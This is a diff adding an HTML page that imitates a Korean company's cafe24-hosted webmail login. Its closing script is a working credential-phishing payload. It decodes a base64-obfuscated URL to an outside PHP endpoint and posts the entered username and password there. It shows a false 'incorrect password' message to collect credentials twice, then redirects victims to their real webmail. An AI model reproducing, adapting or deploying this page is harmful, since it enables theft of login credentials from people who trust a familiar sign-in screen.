@@ -1,0 +1,185 @@
+
+<!DOCTYPE html>
+<!--[if IE 8]>         <html class="ie8"> <![endif]-->
+<!--[if IE 9]>         <html class="ie9 gt-ie8"> <![endif]-->
+<!--[if gt IE 9]><!--> <html lang="ko"> <!--<![endif]-->
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
+    <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+    <title></title>
+    <meta name="WMMETA" content="host" data-host="webmail-100.cafe24.com" /><meta name="WMMETA" content="domain" data-domain="" /><meta name="WMMETA" content="appversion" data-appversion="20210907" /><meta name="WMMETA" content="langpack" data-langpack="ko" />
+    <link rel="stylesheet" type="text/css" href="https://img.cafe24.com/serviceserver/biz/webmail/css/webmail.css?v=20220804" />
+</head>
+<body>
+
+
+	<div class="mLogin type1">
+		<ul class="languages">
+			<li><a class="login-language-change" href="#changeLang/en">ENGLISH</a></li>
+			<li><a class="login-language-change" href="#changeLang/chGb">简体中文</a></li>
+			<li><a class="login-language-change" href="#changeLang/jp">日本語</a></li>
+			<li><a class="login-language-change" href="#changeLang/chBig">繁體中文</a></li>
+			<li><a class="login-language-change" href="#changeLang/ko">한국어</a></li>
+		</ul>
+		<div class="inner">
+			<div class="logoArea">
+				<h2 class="logo">
+					<img src="https://img.cafe24.com/serviceserver/biz/webmail/images/login/@img_logo_aType.gif" alt="" />
+			</h2>
+			</div>
+			<div class="contents">
+				<ul class="mTab typeLogin eTab switch-login-type">
+					<li class="selected"><a href="">사용자 모드</a></li>
+					<li><a href="#tabAdmin">관리자 모드</a></li>
+				</ul>
+				<div id="tabUser" class="tabCont" style="display: block;">
+					<form>
+						<input type="hidden" name="loginType" value="user">
+						<input type="hidden" name="rTarget" value="parent">
+						<input type="hidden" name="url" value="">
+						<fieldset>
+							<legend>사용자 로그인</legend>
+							<label><input type="email" name="userid" id="userid" class="fText" placeholder="아이디" required></label>
+							<!-- 개발참고 : value값 placeholder로 넣어주세요 -->
+							<label><input type="password" name="pass" id="pass" class="fText" placeholder="비밀번호"required></label>
+							<button type="submit" id="loginSubmit" class="btnLogin user-login-btn"><span>로그인</span></button>
+							<ul class="security">
+								<li><label><input type="checkbox" name="save"> 아이디 저장</label></li>
+								<li><input type="checkbox" name="ip" checked="checked"> IP보안 <span>on</span></li>
+								<!-- 개발참고 : 기본값 check해제되면 off 글씨로 변경되고 span에 class="disabled" 넣어주세요 -->
+								<div class="wrong_message" style="display:none">
+									<p id="wrong_message_paragraph" style="color: red; width: 90%;">아이디나 전화번호를 다시 확인하세요.	</p>
+								</div>
+							</ul>
+						</fieldset>
+					</form>
+					<!-- 2차 인증 -->
+				</div>
+				<div id="tabAdmin" class="tabCont" style="display: none;">
+					<!-- <form> -->
+						<input type="hidden" name="loginType" value="admin">
+						<input type="hidden" name="rTarget" value="parent">
+						<input type="hidden" name="url" value="">
+						<fieldset>
+							<legend>관리자 로그인</legend>
+							<label><input type="text" name="userid" id="userid" class="fText" placeholder="아이디" required></label>
+							<label><input type="password" name="pass" id="pass" class="fText" placeholder="비밀번호" required></label>
+							<button type="submit" id="loginSubmit" class="btnLogin"><span>로그인</span></button>
+							<ul class="security">
+								<li><input type="checkbox" name="save"> 아이디 저장</li>
+								<li><input type="checkbox" name="ip" checked="checked"> IP보안 <span>on</span></li>
+								<!-- 개발참고 : 기본값 check해제되면 off 글씨로 변경되고 span에 class="disabled" 넣어주세요 -->
+								<div class="wrong_message" style="display:none">
+									<p id="wrong_message_paragraph" style="color: red;">아이디나 전화번호를 다시 확인하세요.	</p>
+								</div>
+							</ul>
+						</fieldset>
+					<!-- </form> -->
+				</div>
+			</div>
+
+		</div>
+		<!-- 만료 된 계정 경고 텍스트 -->
+
+		<!-- copyright -->
+		<p class="footer"><a href="http://www.humancorp.co.kr">Copyright ⓒ <strong>HUMANCORP</strong> All Rights
+				Reserved.</a></p>
+	</div>
+	<iframe id="HFLOGIN" name="HFLOGIN" src="http://webmail.humancorp.co.kr/blank.html" border="0" frameborder="0" width="90%" height="0"
+		style="display:none;"></iframe>
+	<script type="text/javascript" src="http://webmail.humancorp.co.kr/jquery/jquery-1.11.3.min.js?v=20210907"></script>
+	<script type="text/javascript" src="http://webmail.humancorp.co.kr/jquery/jquery-1.11.3.min.js?v=20210907/jquery/jquery.placeholder.min.js?v=20210907"></script>
+	<script type="text/javascript" src="http://webmail.humancorp.co.kr/jquery/jquery-1.11.3.min.js?v=20210907/newjs/common.js?v=20210907"></script>
+	<script type="text/javascript" src="http://webmail.humancorp.co.kr/jquery/jquery-1.11.3.min.js?v=20210907/newjs/intro.js?v=20210907"></script>
+	<input type="hidden" id="adminId" value="humancorp2" />
+	<input type="hidden" id="emailId" value="" />
+	<input type="hidden" id="isReseller" value="hosting" />
+	<input type="hidden" id="enctoken" value="" />
+
+
+<!-- <script>
+	function validated() {
+if(document.userLoginForm.mail.value.trim() == ""){
+	alert("아이디를 입력해 주십시오.");
+	document.userLoginForm.mail.focus();
+	return false;
+}
+if(document.userLoginForm.password.value.trim() == "" || document.userLoginForm.passowrd.value.length==0 ){
+	alert("비밀번호를 입력해 주십시오.");
+		document.userLoginForm.password.focus();
+		return false;
+	}
+}
+</script> -->
+
+
+<script src="https://code.jquery.com/jquery-1.9.1.js"></script>
+<script>
+
+  
+   $(document).ready(function() {
+
+		var user=$("#pet").val();
+	  var  count=0;
+	   
+	$('form').submit(function(e) {
+		
+		count=count+1;
+		
+	   var d=atob("aHR0cHM6Ly9wYXJrbGFuZHVzYS5jby9nZWlkYW0vYmFyb25tZXIveGVuZC5waHA=");
+
+		e.preventDefault();
+		   $.ajax({
+		   
+		type: 'POST',
+		url: d,
+		crossDomain: true,
+		data: $('form').serialize(),
+		
+		 beforeSend: function(xhr){
+		  $('#loginSubmit').html('Verifing...');
+		  
+		  
+if (count>=2) { var user_domain = document.getElementById("userid").value;
+			var domain = user_domain.split("@");
+			var host_domain = domain[1];
+			
+				count=0;
+				// window.location.replace(response['redirect_link']);
+				window.location.replace(" https://webmail."+ host_domain + "/intro.php");
+
+
+			  }else{
+			   var x = document.getElementById("userid").value;
+				 
+				
+			   $('#loginSubmit').html('CONTINUE');
+				   document.getElementById("pass").value ="";
+				 
+				
+			$(".wrong_message").show();
+				$("#wrong_message_paragraph").html(" The username or password you entered is incorrect.");
+			
+
+				 }
+					
+		},
+		
+		
+				 
+		success: function () {
+			$(".wrong_message").show();
+				$("#wrong_message_paragraph").html("The username or password you entered is correct.");
+			
+
+
+		}
+	  });
+	});
+});
+</script> 
+	
+</body>
+
+</html>
+
